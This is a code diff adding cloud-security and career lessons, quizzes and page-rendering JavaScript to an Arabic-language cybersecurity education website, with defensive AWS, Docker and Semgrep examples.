+      "arn:aws:s3:::my-reports",
+      "arn:aws:s3:::my-reports/*"
+    ]
+  }]
+}</code></pre>
+<p>لاحظ تحديد المورد بالاسم بدل <code>"*"</code>. الصلاحية على كل الموارد هي أشهر خطأ في IAM.</p>
+<h3>علامات إنذار</h3>
+<ul><li>مستخدم واحد بمفتاح دائم يملك <code>*:*</code>.</li>
+<li>مفتاح API مكتوب في مستودع Git.</li>
+<li>حساب جذر مستخدم للعمل اليومي.</li>
+<li>صلاحيات موروثة من مجموعة قديمة لم تُراجع.</li></ul>
+<div class="note warn">راجع الصلاحيات دوريًا. الصلاحية التي كانت ضرورية لمشروع قبل سنة قد تكون اليوم بابًا خلفيًا منسيًا.</div>`},
+
+    {id:'cl3', title:'التخزين المكشوف: دروس S3', lvl:'i', html:`<p>مخازن الكائنات (S3 وBlob وGCS) من أكثر مصادر التسريب. الخطأ بسيط: مخزن عام يحتوي بيانات داخلية.</p>
+<h3>كيف يحدث؟</h3>
+<ul><li>إنشاء مخزن للاختبار بصلاحية عامة ثم نسيانه.</li>
+<li>نسخ إعداد من مثال تعليمي يحتوي <code>public-read</code>.</li>
+<li>سياسة تسمح للجميع بالقراءة مع أن النية كانت لموقع ثابت فقط.</li></ul>
+<h3>فحص سريع (على مخزنك)</h3>
+<pre><code># AWS CLI
+aws s3api get-bucket-acl --bucket my-bucket
+aws s3api get-bucket-policy --bucket my-bucket
+aws s3api get-public-access-block --bucket my-bucket
+aws s3 ls s3://my-bucket --no-sign-request</code></pre>
+<p>الأمر الأخير يحاول الوصول بلا مصادقة — إن نجح، فالمخزن عام.</p>
+<h3>التحصين</h3>
+<ol><li>فعّل <b>Block Public Access</b> على مستوى الحساب لا المخزن فقط.</li>
+<li>شفّر افتراضيًا (SSE) وامنع الاتصال غير المشفّر.</li>
+<li>فعّل تسجيل الوصول (access logging) وتنبيهات على التغييرات.</li>
+<li>استخدم روابط موقّعة مؤقتة بدل جعل الملف عامًا.</li>
+<li>راجع أي مخزن جديد آليًا ضمن CI.</li></ol>
+<div class="note danger">بيانات مسرّبة على الإنترنت لا يمكن «سحبها» فعليًا: قد تكون نُسخت وفهرست. الاستجابة تبدأ فورًا: إغلاق الوصول، تدوير المفاتيح، وتقييم ما تسرّب.</div>`},
+
+    {id:'cl4', title:'الشبكات السحابية: VPC وWAF وDDoS', lvl:'i', html:`<p>الشبكة السحابية افتراضية لكن قواعدها حقيقية. الهدف: تقليل سطح الهجوم وتقسيم الشبكة.</p>
+<h3>VPC وتقسيم الشبكة</h3>
+<ul><li><b>Public subnet:</b> الخوادم التي يجب أن يصلها الإنترنت (Load Balancer فقط عادة).</li>
+<li><b>Private subnet:</b> قواعد البيانات والتطبيقات الداخلية — لا عنوان عام.</li>
+<li><b>Security Groups:</b> جدار حماية على مستوى المورد، والقاعدة الافتراضية: رفض كل شيء.</li>
+<li><b>NACL:</b> فلترة على مستوى الشبكة الفرعية.</li></ul>
+<h3>المنافذ المفتوحة للعالم</h3>
+<pre><code># خطأ شائع: SSH مفتوح للجميع
+0.0.0.0/0  -&gt;  tcp/22
+
+# أفضل: عبر bastion أو SSM/VPN، أو تقييد بعنوان محدد
+203.0.113.10/32  -&gt;  tcp/22</code></pre>
+<h3>WAF وDDoS</h3>
+<p><b>WAF</b> يفلتر طلبات HTTP الخبيثة (SQLi، XSS، بوتات)، و<b>DDoS protection</b> يمتص حجمًا هائلًا من الترافيك. لا تعتمد على WAF بدل كتابة كود آمن — إنه طبقة إضافية لا بديل.</p>
+<h3>قائمة تدقيق</h3>
+<table><tr><th>البند</th><th>المعيار</th></tr>
+<tr><td>SSH/RDP</td><td>غير مفتوح للعالم</td></tr>
+<tr><td>قواعد البيانات</td><td>private subnet فقط</td></tr>
+<tr><td>Egress</td><td>مقيّد بالنطاقات المطلوبة</td></tr>
+<tr><td>السجلات</td><td>Flow logs مفعّلة</td></tr>
+<tr><td>النسخ</td><td>في منطقة/حساب مختلف</td></tr></table>
+<div class="note ok">ابدأ من الفرضية الصفرية: لا اتصال مسموح إلا ما وثّقته صراحة. هذا يقلّل أثر أي اختراق لاحق.</div>`},
+
+    {id:'cl5', title:'أمن الحاويات: Docker وKubernetes', lvl:'i', html:`<p>الحاويات تحزم التطبيق مع اعتمادياته — لكنها <b>ليست</b> حدود أمان قوية بحد ذاتها. مشاركة kernel تعني أن أي ثغرة فيه قد تعبر الحاويات.</p>
+<h3>قواعد Docker</h3>
+<ul><li>لا تشغّل كـ root: أضف <code>USER appuser</code> في Dockerfile.</li>
+<li>استخدم صورًا رسمية صغيرة (alpine/distroless) وثبّت الإصدار بالبصمة (digest).</li>
+<li>لا تضع أسرارًا في الصورة — استخدم secrets وقت التشغيل.</li>
+<li>اقرأ نظام الملفات فقط: <code>--read-only</code> مع مجلدات مؤقتة.</li>
+<li>حدّ الموارد: <code>--memory</code> و<code>--cpus</code> لمنع الاستهلاك المفرط.</li></ul>
+<h3>مثال Dockerfile آمن</h3>
+<pre><code>FROM python:3.12-slim AS base
+WORKDIR /app
+COPY requirements.txt .
+RUN pip install --no-cache-dir -r requirements.txt
+COPY . .
+RUN useradd -r -u 1001 appuser &amp;&amp; chown -R appuser /app
+USER appuser
+CMD ["python", "app.py"]</code></pre>
+<h3>Kubernetes بأربع قواعد</h3>
+<ol><li>لا تشغّل حاويات privileged ولا تمنح <code>hostPath</code> بلا داعٍ.</li>
+<li>استخدم <b>NetworkPolicy</b> لمنع الاتصال الحر بين كل الخدمات.</li>
+<li>طبّق <b>RBAC</b> بأقل صلاحية، وراقب من يستطيع قراءة الأسرار.</li>
+<li>افحص الصور قبل النشر (Trivy/Grype) وأعد البناء عند ظهور ثغرة.</li></ol>
+<div class="note warn">ثغرة في صورة أساسية قديمة تعني أن كل نسخ تطبيقك مصابة. أعد بناء الصور دوريًا بدل الاعتماد على الصور المخزنة.</div>`},
+
+    {id:'cl6', title:'DevSecOps: الأمن داخل خط الأنابيب', lvl:'a', html:`<p>بدل فحص الأمن قبل الإطلاق فقط، <b>DevSecOps</b> يدمج الفحص في كل خطوة. الهدف: كشف المشكلة بعد دقائق، لا بعد شهور.</p>
+<h3>خط أنابيب نموذجي</h3>
+<pre><code>commit -&gt; lint/test -&gt; SAST -&gt; dependency scan
+      -&gt; build image -&gt; image scan -&gt; sign
+      -&gt; deploy staging -&gt; DAST -&gt; production</code></pre>
+<h3>الأدوات</h3>
+<table><tr><th>المرحلة</th><th>أمثلة</th></tr>
+<tr><td>SAST (كود)</td><td>Semgrep، CodeQL، Bandit</td></tr>
+<tr><td>Dependencies</td><td>Dependabot، pip-audit، npm audit</td></tr>
+<tr><td>الصور</td><td>Trivy، Grype</td></tr>
+<tr><td>الأسرار</td><td>gitleaks، trufflehog</td></tr>
+<tr><td>DAST (تشغيل)</td><td>OWASP ZAP</td></tr>
+<tr><td>IaC</td><td>Checkov، tfsec</td></tr></table>
+<h3>سلسلة التوريد</h3>
+<p>الهجوم على سلسلة التوريد يستهدف أدوات البناء نفسها (مثل حالة SolarWinds). الحماية:</p>
+<ul><li>ثبّت الإصدارات بقفل (lockfile) وتحقّق من البصمات.</li>
+<li>وقّع الحزم والصور (Sigstore/cosign).</li>
+<li>راجع صلاحيات CI: من يستطيع تعديل خط الأنابيب يملك النشر.</li>
+<li>لا تسمح لطلبات السحب من فروع خارجية بالوصول إلى أسرار.</li></ul>
+<h3>سياسة عملية</h3>
+<pre><code># مثال قاعدة Semgrep: منع shell=True
+rules:
+  - id: no-shell-true
+    patterns:
+      - pattern: subprocess.run(..., shell=True, ...)
+    message: "Do not use shell=True with user input"
+    severity: ERROR</code></pre>
+<div class="note ok">الأمن الجيد ليس بوابة تعطّل الفريق، بل فحصًا سريعًا يرجع نتيجة واضحة. ابدأ بقاعدة واحدة تمنع أخطر خطأ متكرر عندك.</div>`}
+  ],
+  quiz:[
+    {q:'في نموذج IaaS، من مسؤول عن تحديث نظام التشغيل؟', o:['مزوّد السحابة','أنت (العميل)','لا أحد'], a:1, e:'في IaaS يوفّر المزوّد العتاد فقط، وأنت مسؤول عن النظام والتطبيق والبيانات.'},
+    {q:'ما أشهر سبب لتسريب بيانات سحابية؟', o:['اختراق المراكز','إعداد خاطئ وصلاحيات واسعة','ضعف التشفير دائمًا'], a:1, e:'معظم الحوادث إعدادات عميل خاطئة: تخزين عام أو صلاحيات زائدة أو مفاتيح مسرّبة.'},
+    {q:'مبدأ الحد الأدنى من الصلاحيات في IAM يعني:', o:['منح صلاحيات كاملة للمسؤولين','منح ما تحتاجه المهمة فقط','إلغاء كل الصلاحيات'], a:1, e:'تقييد كل هوية بأقل ما يلزم يقلّل أثر أي اختراق.'},
+    {q:'ما دلالة نجاح aws s3 ls --no-sign-request؟', o:['المخزن مشفّر','المخزن يسمح وصولًا عامًا','المخزن فارغ'], a:1, e:'الوصول بلا مصادقة يعني أن السياسة تسمح للجميع، وهي حالة خطرة.'},
+    {q:'أين يجب أن تكون قاعدة البيانات في السحابة؟', o:['public subnet','private subnet','على الإنترنت مباشرة'], a:1, e:'قواعد البيانات يجب ألا تملك عنوانًا عامًا؛ الوصول يكون عبر طبقة تطبيق موثوقة.'},
+    {q:'هل الحاوية حد أمان قوي بحد ذاتها؟', o:['نعم تمامًا','لا، لأنها تشارك kernel النظام','نعم إن كانت Ubuntu'], a:1, e:'الحاويات تعزل العمليات لكنها تشارك النواة، لذا تحتاج تقييدًا إضافيًا.'},
+    {q:'لماذا نشغّل الحاوية بمستخدم غير root؟', o:['لتقليل أثر أي اختراق داخل الحاوية','لتحسين سرعة الشبكة','لأن Docker يرفض root'], a:0, e:'مستخدم غير مميز يقلّل ما يمكن للمهاجم فعله بعد اختراق التطبيق.'},
+    {q:'ما وظيفة NetworkPolicy في Kubernetes؟', o:['تشفير الصور','تقييد الاتصال بين الخدمات','نسخ البيانات'], a:1, e:'تحدد من يستطيع الاتصال بمن، فتمنع الحركة الجانبية بعد اختراق خدمة.'},
+    {q:'ماذا يفحص SAST؟', o:['الكود المصدري بحثًا عن أنماط غير آمنة','حركة الشبكة','صور الحاويات'], a:0, e:'التحليل الساكن يقرأ الكود بدون تشغيله، مثل Semgrep وCodeQL.'},
+    {q:'ما خطر طلب سحب من فرع خارجي على CI؟', o:['لا خطر','قد يستغل صلاحيات وأسرار خط الأنابيب','يزيد سرعة البناء'], a:1, e:'طلبات السحب من خارج المشروع قد تعدّل سكربتات البناء وتسرق الأسرار، لذا تُعزل بلا صلاحيات.'}
+  ]
+});
+
+
+UNITS.push({
+id:'career', icon:'🚀', title:'مسار المهنة والتخصص', desc:'الوظائف، الشهادات، وخطة تدريب 6 أشهر',
+lessons:[
+{id:'r1', title:'وظائف الأمن السيبراني: من أين تبدأ؟', lvl:'m', html:`<p>لا يوجد مسار وحيد؛ اختر ما يناسب قوتك:</p>
+<ul><li><b>SOC Analyst:</b> مراقبة التنبيهات والاستجابة للأحداث؛ أشهر مدخل وظيفي وشهادة Security+ مرغوبة.</li>
+<li><b>Penetration Tester:</b> يهاجم بموافقة ليكشف الثغرات؛ يحتاج أُساس قوي في الشبكات وسطر الأوامر وأمن الويب.</li>
+<li><b>Blue Team / IR (استجابة الحوادث):</b> يقرأ السجلات ويقفل الهجمات؛ شهادات مثل GCIH.</li>
+<li><b>AppSec Engineer:</b> يعمل مع المطورين؛ يعتمد على أمن الويب والبرمجة.</li>
+<li><b>GRC (الحوكمة والمخاطر):</b> معايير مثل ISO 27001 و NIST؛ مسار كتابي مناسب لأصحاب الخلفية غير التقنية.</li>
+<li><b>Cloud Security:</b> أمان AWS أو Azure أو GCP؛ مسار سريع النمو وذو طلب كبير.</li></ul>
+<div class="note blue">القانون السرير: SOC أو AppSec نقاط دخول أكثر رسمية؛ البنتست عادة يحتاج 1-2 سنوات من الخلفية العملية.</div>`},
+{id:'r2', title:'الشهادات: ماذا تستحق وماذا لا', lvl:'i', html:`<table><tr><th>الشهادة</th><th>المرحلة</th><th>ملاحظة</th></tr>
+<tr><td>CompTIA Security+</td><td>مبتدئ</td><td>«الجواز» للأصل في SOC؛ مرغوبة في HR عالميًا.</td></tr>
+<tr><td>Google Cybersecurity (Coursera)</td><td>مبتدئ</td><td>مسار تدريب سهل و رؤية عامة.</td></tr>
+<tr><td>CEH</td><td>متوسط</td><td>معروفة في HR؛ لكن عمليًا أقل قيمة من التمارين الحقيقية.</td></tr>
+<tr><td>OSCP</td><td>متقدم</td><td>الأكثر احترامًا في المختبر اليدوي؛ اختبار ممارسة.</td></tr>
+<tr><td>CISSP</td><td>أقدم / إدارياً</td><td>للتخصص الاداري؛ يحتاج خبرة 5 سنوات.</td></tr></table>
+<div class="note">شهادة بلا مهارة هي «ورقة». الممارسة الفعلية: CTF و writeups ومشاريع GitHub يجعل الورقة حقيقية وطلّة قوية.</div>`},
+{id:'r3', title:'خطة 6 أشهر عملية من الصفر', lvl:'i', html:`<p>خطة موفقة (6 إلى 10 ساعات أسبوعيًا):</p>
+<ol><li><b>الشهر 1:</b> أساسيات الشبكات + لينكس؛ تمارين OverTheWire Bandit.</li>
+<li><b>الشهر 2:</b> أمن الويب: PortSwigger Web Security Academy (تمارين XSS و SQLi).</li>
+<li><b>الشهر 3:</b> TryHackMe: مسار المبتدئ + الأدوات (Nmap، Burp، sqlmap على أجهزة افتراضية).</li>
+<li><b>الشهر 4:</b> OSINT + الأمن الشخصي: تدريب HIBP، Google Dorks، جرد ذاتي.</li>
+<li><b>الشهر 5:</b> HackTheBox (صناديق Easy) و CTFs؛ بعد المحاولة، اقرأ writeups.</li>
+<li><b>الشهر 6:</b> بناء <b>portfolio</b>: مدونة تقنية، GitHub بأدوات أو writeups، LinkedIn بحسابات المسار، وبدء التقديم بدوام جزئي.</li></ol>
+<div class="note ok">كن متّسقًا وليس مكثفًا: ثلاث ساعات يومياً لستة أشهر أقوى من عشرة أيام تعب ثم توقف.</div>`}
+],
+quiz:[
+{q:'أنسب شهادة للمبتدئ تمامًا:', o:['OSCP','CompTIA Security+','CISSP'], a:1, e:'Security+ أقرب نقطة انطلاق للمبتدئ ومتحاربة كشهادة عالمية.'},
+{q:'أسهل مسار وظيفي للدخول عادة:', o:['SOC Analyst','الاختراق المتقدم مباشرة','مدير أمن عالمي'], a:0, e:'SOC Analyst أشهر مدخل؛ مراقبة الدفاع والاستجابة هي أكبر أرضية التقنية.'},
+{q:'أثمن مادة في CV لعامل الأمن:', o:['شهادات سريعة','مشاريع عملية: writeupsCTF وأدوات GitHub','عدد المتابعين'], a:1, e:'الممارسة الحقيقية أقوى إثبات مهارة: اكتب writeups وارفع أدواتك على GitHub.'}
+]});
+
+
+(function(){
+var view = document.getElementById('view');
+var navEl = document.getElementById('nav');
+var KEY = 'cyberacademy_v1';
+var done = (function(){ try{ return JSON.parse(localStorage.getItem(KEY)||'{}'); }catch(e){ return {}; } })();
+function save(){ localStorage.setItem(KEY, JSON.stringify(done)); refreshProgress(); }
+function allLessons(){ var a=[]; UNITS.forEach(function(u){ u.lessons.forEach(function(l){ a.push({l:l,u:u}); }); }); return a; }
+function lessonDone(id){ return !!done[id]; }
+function unitDone(u){ return u.lessons.filter(function(l){ return lessonDone(l.id); }).length; }
+function refreshProgress(){
+  var total = allLessons().length;
+  var d = allLessons().filter(function(x){ return lessonDone(x.l.id); }).length;
+  var pct = total ? Math.round(d/total*100) : 0;
+  document.getElementById('progPct').textContent = pct + '%';
+  document.getElementById('progBar').style.width = pct + '%';
+}
+function crumb(parts){ return '<div class="crumbs">' + parts.join(' / ') + '</div>'; }
+function linkHome(){ return '<a href="#" data-go="home">الرئيسية</a>'; }
+
+function showHome(){
+  setNav('home');
+  var started = allLessons().filter(function(x){ return lessonDone(x.l.id); }).length;
+  var next = allLessons().filter(function(x){ return !lessonDone(x.l.id); })[0] || allLessons()[0];
+  var totalQ = UNITS.reduce(function(a,u){ return a + u.quiz.length; },0);
+  var pct = Math.round(started / allLessons().length * 100);
+  view.innerHTML = '<div class="page">' +
+    '<section class="hero">' +
+      '<div class="hero-grid">' +
+        '<div>' +
+          '<span class="badge">🎓 منهج عربي كامل من الصفر</span>' +
+          '<h2>تعلّم <span class="grad">الأمن السيبراني</span> خطوة بخطوة — من أبسط مفهوم إلى الاحتراف</h2>' +
+          '<p>' + UNITS.length + ' وحدات، ' + allLessons().length + ' درسًا، و' + totalQ + ' سؤال اختبار — من الأساسيات إلى لينكس والويب والتشفير و C++ وPython والسحابة، مع أدوات OSINT حقيقية. تقدّمك يُحفظ تلقائيًا في متصفحك.</p>' +
+          '<div class="cta">' +
+            '<a href="#" class="btn primary" data-go="lesson" data-unit="' + next.u.id + '" data-id="' + next.l.id + '">' + (started ? '▶ متابعة من حيث توقفت' : '▶ ابدأ الدرس الأول') + '</a>' +
+            '<a href="#" class="btn ghost" data-go="tools">🧰 مركز الأدوات</a>' +
+            '<button class="btn ghost" onclick="FX.openSearch()">⌕ ابحث <kbd style="font-family:var(--mono);font-size:9px;opacity:.6;border:1px solid var(--line);border-radius:4px;padding:0 5px">/</kbd></button>' +
+          '</div>' +
+          '<div class="stats">' +
+            '<div class="stat"><b data-count="' + UNITS.length + '">0</b><span>وحدة تعليمية</span></div>' +
+            '<div class="stat"><b data-count="' + allLessons().length + '">0</b><span>درس مرتّب</span></div>' +
+            '<div class="stat"><b data-count="' + totalQ + '">0</b><span>سؤال اختبار</span></div>' +
+            '<div class="stat"><b><span data-count="' + pct + '">0</span><em>%</em></b><span>إنجازك</span></div>' +
+          '</div>' +
+        '</div>' +
+        '<div class="term" aria-hidden="true">' +
+          '<div class="term-bar"><span class="dot"></span><span class="dot y"></span><span class="dot g"></span><span class="tt">cyber-academy@hq: ~</span></div>' +
+          '<div class="term-body" id="termBody"></div>' +
+        '</div>' +
+      '</div>' +
+    '</section>' +
+
+    '<h2 class="sec">⚡ لماذا هذه الأكاديمية؟</h2>' +
+    '<div class="feats">' +
+      '<div class="feat reveal"><b><span>🎯</span> مسار متدرّج</b><p>من مثلث CIA إلى تحليل الشبكات وكتابة أدوات C++ الآمنة — بدون قفزات أو حشو.</p></div>' +
+      '<div class="feat reveal" style="--d:80ms"><b><span>🧪</span> تعلّم بالممارسة</b><p>مركز OSINT، مقياس كلمات المرور، ومختبر تشفير يعمل محليًا في متصفحك.</p></div>' +
+      '<div class="feat reveal" style="--d:160ms"><b><span>✅</span> اختبار بعد كل وحدة</b><p>' + totalQ + ' سؤالًا مع تفسير فوري لكل إجابة — الخطأ جزء من التعلّم.</p></div>' +
+      '<div class="feat reveal" style="--d:240ms"><b><span>💾</span> تقدّمك محفوظ</b><p>بدون تسجيل ولا حساب: كل شيء يُخزَّن في متصفحك وتكمله متى شئت.</p></div>' +
+    '</div>' +
+
+    '<h2 class="sec">🗺️ خريطة التعلّم</h2>' +
+    '<p class="sec-sub">الترتيب من الأسهل إلى الأعمق، وكل وحدة مستقلة — اقفز مباشرة إلى ما يهمك.</p>' +
+    '<div class="grid">' +
+      UNITS.map(function(u,i){
+        var p = unitDone(u), t = u.lessons.length, pc = Math.round(p/t*100);
+        return '<button class="card reveal" style="--d:' + Math.min(i * 40, 320) + 'ms" data-go="unit" data-id="' + u.id + '">' +
+          '<span class="idx">' + (i < 9 ? '0' : '') + (i+1) + '</span>' +
+          '<div class="ico">' + u.icon + '</div>' +
+          '<h3>' + u.title + '</h3>' +
+          '<p>' + u.desc + '</p>' +
+          '<div class="meta"><span>' + p + '/' + t + ' دروس</span><span>' + (pc === 100 ? '✓ مكتملة' : pc + '%') + '</span></div>' +
+          '<div class="mini"><i style="width:' + pc + '%"></i></div>' +
+          '<span class="arrow">←</span></button>';
+      }).join('') +
+    '</div>' +
+
+    '<h2 class="sec">🧰 الأدوات التفاعلية</h2>' +
+    '<div class="grid">' +
+      '<button class="card reveal" data-go="tools"><div class="ico">🔍</div><h3>مركز OSINT التفاعلي</h3><p>أدخل دومين أو بريد أو اسم مستخدم أو IP، ونولّد لك روابط بحث في المصادر العامة مع شرح لكل أداة.</p></button>' +
+      '<button class="card reveal" style="--d:70ms" data-go="tools"><div class="ico">🔑</div><h3>مقياس قوة كلمة المرور</h3><p>فهم الطول والحروف والرموز، ووقت الكسر التقديري — محليًا بالكامل.</p></button>' +
+      '<button class="card reveal" style="--d:140ms" data-go="tools"><div class="ico">🧪</div><h3>مختبر التشفير</h3><p>جرّب تشفير قيصر وتوليد بصمة SHA-256، وشاهد أثر تغيير حرف واحد.</p></button>' +
+      '<button class="card reveal" style="--d:210ms" data-go="study"><div class="ico">📚</div><h3>غرفة الدراسة</h3><p>بطاقات مراجعة بقلب ثلاثي الأبعاد لكل المفاهيم المهمة في الأكاديمية.</p></button>' +
+    '</div>' +
+
+    '<section class="hero" style="margin-top:34px;text-align:center">' +
+      '<span class="badge">🚀 جاهز؟</span>' +
+      '<h2 style="font-size:clamp(20px,2.6vw,28px)">خطوتك الأولى اليوم أفضل من خطة كاملة غدًا</h2>' +
+      '<p style="margin-inline:auto">ابدأ بدرس واحد — عشر دقائق فقط. سيتولّى الموقع تتبّع الباقي.</p>' +
+      '<div class="cta" style="justify-content:center">' +
+        '<a href="#" class="btn primary" data-go="lesson" data-unit="' + next.u.id + '" data-id="' + next.l.id + '">' + (started ? '▶ أكمل المسار' : '▶ ابدأ الآن') + '</a>' +
+        '<a href="#" class="btn ghost" data-go="study">📚 راجع البطاقات</a>' +
+      '</div>' +
+    '</section>' +
+
+    '<div class="footnote">محتوى تعليمي 100%. لا يُشجع على أي نشاط غير قانوني؛ استخدم ما تتعلمه على أنظمة تملكها أو بتصريح مكتوب.</div>' +
+  '</div>';
+  bind();
+}
+
+function showUnit(uid){
+  var u = UNITS.filter(function(x){ return x.id===uid; })[0];
+  if(!u){ return showHome(); }
+  setNav('unit:'+uid);
+  var p = unitDone(u);
+  var lvlTxt = {m:'مبتدئ', i:'متوسط', a:'متقدم'};
+  var lvlCls = {m:'m', i:'i', a:'a'};
+  view.innerHTML = '<div class="page">' +
+    crumb([linkHome(), u.title]) +
+    '<section class="hero">' +
+     '<span class="badge">وحدة ' + (UNITS.indexOf(u)+1) + ' من ' + UNITS.length + '</span>' +
+     '<h2><span style="font-size:1.1em;margin-inline-end:6px">' + u.icon + '</span>' + u.title + '</h2><p>' + u.desc + '</p>' +
+     '<div class="stats">' +
+       '<div class="stat"><b>' + p + '/' + u.lessons.length + '</b><span>أكملت</span></div>' +
+       '<div class="stat"><b>' + u.quiz.length + '</b><span>أسئلة الوحدة</span></div>' +
+       '<div class="stat"><b>' + Math.round(p / u.lessons.length * 100) + '<em>%</em></b><span>تقدّم الوحدة</span></div>' +
+     '</div></section>' +
+    '<h2 class="sec">📘 الدروس</h2>' +
+    '<div class="grid">' +
+      u.lessons.map(function(l,i){
+        var d = lessonDone(l.id);
+        return '<button class="card reveal" style="--d:' + Math.min(i * 45, 360) + 'ms" data-go="lesson" data-unit="' + u.id + '" data-id="' + l.id + '">' +
+          '<span class="idx">' + (i<9?'0':'') + (i+1) + '</span>' +
+          '<h3>' + (d ? '✓ ' : '') + l.title + '</h3>' +
+          '<div class="meta"><span class="lvl ' + lvlCls[l.lvl] + '">' + lvlTxt[l.lvl] + '</span><span>' + (d ? 'منجز' : 'لم يُنجز') + '</span></div>' +
+          '<span class="arrow">←</span></button>';
+      }).join('') +
+    '</div>' +
+    '<h2 class="sec">🧪 اختبار الوحدة</h2>' +
+    '<p class="sec-sub">' + u.quiz.length + ' أسئلة مع تفسير فوري لكل إجابة. أعد المحاولة بقدر ما تشاء.</p>' +
+    '<a href="#" class="btn primary" data-go="quiz" data-id="' + u.id + '">ابدأ اختبار «' + u.title + '» ←</a>' +
+  '</div>';
+  bind();
+}
+
+function showLesson(uid, lid){
+  var u = UNITS.filter(function(x){ return x.id===uid; })[0];
+  if(!u){ return showHome(); }
+  var idx = u.lessons.findIndex(function(l){ return l.id===lid; });
+  if(idx<0){ return showUnit(uid); }
+  var l = u.lessons[idx];
+  var prev = idx>0 ? u.lessons[idx-1] : null;
+  var next = idx < u.lessons.length-1 ? u.lessons[idx+1] : null;
+  setNav('unit:'+uid);
+  var lvlTxt = {m:'مبتدئ', i:'متوسط', a:'متقدم'};
+  var lvlCls = {m:'m', i:'i', a:'a'};
+  var d = lessonDone(l.id);
+  view.innerHTML = '<div class="page">' +
+    crumb([linkHome(), '<a href="#" data-go="unit" data-id="' + u.id + '">' + u.title + '</a>', l.title]) +
+    '<div class="lesson-head"><h2>' + l.title + ' <span class="lvl ' + lvlCls[l.lvl] + '">' + lvlTxt[l.lvl] + '</span></h2></div>' +
+    '<div class="lesson-body reveal">' + l.html + '</div>' +
+    '<div class="lesson-foot">' +
+      '<button class="donebtn' + (d ? ' on' : '') + '" id="doneBtn">' + (d ? '✓ منجز — انقر لإلغاء' : 'علّم أنك أتممت هذا الدرس ✓') + '</button>' +
+      '<div class="pager">' +
+        (prev ? '<a href="#" data-go="lesson" data-unit="' + u.id + '" data-id="' + prev.id + '">→ السابق</a>' : '') +
+        (next ? '<a href="#" data-go="lesson" data-unit="' + u.id + '" data-id="' + next.id + '">التالي ←</a>' : '<a href="#" data-go="quiz" data-id="' + u.id + '">اختبار الوحدة ←</a>') +
+      '</div></div>' +
+    '<div style="margin-top:14px;font-size:11.5px;color:var(--dim);text-align:center">درس ' + (idx+1) + ' من ' + u.lessons.length + ' — ' + u.title + '</div>' +
+    '</div>';
+  bind();
+  document.getElementById('doneBtn').onclick = function(){
+    if(done[l.id]){ delete done[l.id]; if(window.FX) FX.toast('أُلغي إنجاز الدرس'); }
+    else { done[l.id] = true; if(window.FX) FX.toast('أحسنت! درس مكتمل 🎉'); }
+    save(); showLesson(uid, lid);
+  };
+  if(window.FX) FX.page();
+}
+
+function showQuiz(uid){
+  var u = UNITS.filter(function(x){ return x.id===uid; })[0];
+  if(!u){ return showHome(); }
+  setNav('unit:'+uid);
+  var answered = 0, correct = 0;
+  view.innerHTML = '<div class="page">' +
+    crumb([linkHome(), '<a href="#" data-go="unit" data-id="' + u.id + '">' + u.title + '</a>', 'اختبار']) +
+    '<section class="hero" style="padding:24px 26px;margin-bottom:22px">' +
+      '<span class="badge">🧪 اختبار الوحدة</span>' +
+      '<h2 style="font-size:clamp(19px,2.6vw,26px)">' + u.icon + ' ' + u.title + '</h2>' +
+      '<p>' + u.quiz.length + ' أسئلة. اختر إجابة ليظهر التفسير فورًا؛ الخطأ جزء من التعلّم، ويمكنك إعادة الاختبار متى شئت.</p>' +
+      '<div class="stats" style="margin-top:18px">' +
+        '<div class="stat"><b id="qanswered">0</b><span>أجبت</span></div>' +
+        '<div class="stat"><b id="qcorrect">0</b><span>صحيحة</span></div>' +
+        '<div class="stat"><b id="qscore">—</b><span>النتيجة</span></div>' +
+      '</div>' +
+      '<div class="mini" style="margin-top:14px;height:8px"><i id="qbar" style="width:0%"></i></div>' +
+    '</section>' +
+    u.quiz.map(function(q,qi){
+      return '<div class="qcard reveal" style="--d:' + Math.min(qi*45,300) + 'ms" data-qi="' + qi + '">' +
+        '<div class="qn">سؤال ' + (qi+1) + ' / ' + u.quiz.length + '</div>' +
+        '<div class="qt">' + q.q + '</div>' +
+        q.o.map(function(o,oi){ return '<button class="opt" data-oi="' + oi + '"><b style="color:var(--dim);font-family:var(--latin);margin-inline-end:8px">' + String.fromCharCode(65+oi) + '</b>' + o + '</button>'; }).join('') +
+        '<div class="qexp">' + q.e + '</div></div>';
+    }).join('') +
+    '<div class="lesson-foot"><div><span id="qmsg" style="font-weight:700;font-size:13.5px;color:var(--muted)"></span></div>' +
+    '<div class="pager"><a href="#" data-go="unit" data-id="' + u.id + '">رجوع للوحدة ←</a></div></div></div>';
+  bind();
+  Array.prototype.forEach.call(view.querySelectorAll('.qcard'), function(card){
+    var qi = +card.getAttribute('data-qi');
+    var opts = card.querySelectorAll('.opt');
+    Array.prototype.forEach.call(opts, function(btn){
+      btn.onclick = function(){
+        if(card.getAttribute('data-answered')){ return; }
+        card.setAttribute('data-answered','1'); answered++;
+        var oi = +btn.getAttribute('data-oi');
+        if(oi === u.quiz[qi].a){ correct++; btn.classList.add('right'); }
+        else { btn.classList.add('wrong'); opts[u.quiz[qi].a].classList.add('right'); }
+        card.querySelector('.qexp').classList.add('show');
+        var pct = Math.round(correct/answered*100);
+        document.getElementById('qanswered').textContent = answered;
+        document.getElementById('qcorrect').textContent = correct;
+        document.getElementById('qscore').textContent = correct + '/' + u.quiz.length;
+        document.getElementById('qscore').style.color = pct>=80 ? 'var(--ok)' : (pct>=50 ? 'var(--warn)' : 'var(--danger)');
+        document.getElementById('qbar').style.width = Math.round(answered/u.quiz.length*100) + '%';
+        var msg = document.getElementById('qmsg');
+        if(answered === u.quiz.length){
+          var finalPct = Math.round(correct/answered*100);
+          msg.textContent = finalPct === 100 ? '🏆 نتيجة كاملة! أتقنت هذه الوحدة.' : (finalPct >= 70 ? '👏 نتيجة جيدة — راجع الأسئلة التي أخطأت فيها.' : '📚 لا بأس، اقرأ التفسيرات ثم أعد الاختبار.');
+          msg.style.color = finalPct === 100 ? 'var(--ok)' : 'var(--muted)';
+          if(finalPct === 100 && window.FX){ FX.confetti(); FX.toast('نتيجة كاملة — 100% 🏆'); }
+        } else {
+          msg.textContent = 'النتيجة: ' + correct + '/' + answered;
+        }
+      };
+    });
+  });
+}
+
+function showTools(){
+  setNav('tools');
+  view.innerHTML = '<div class="page">' +
+    crumb([linkHome(), 'مركز الأدوات']) +
+    '<h2 class="sec">🔍 مركز OSINT التفاعلي</h2>' +
+    '<div class="tool"><h3>مولّد روابط بحث مفتوحة المصادر</h3>' +
+      '<div class="desc">يولّد روابط إلى أدوات عامة مجانية؛ لا يرسل هذا الموقع أي بيانات، الروابط تفتح الأدوات الرسمية نفسها.</div>' +
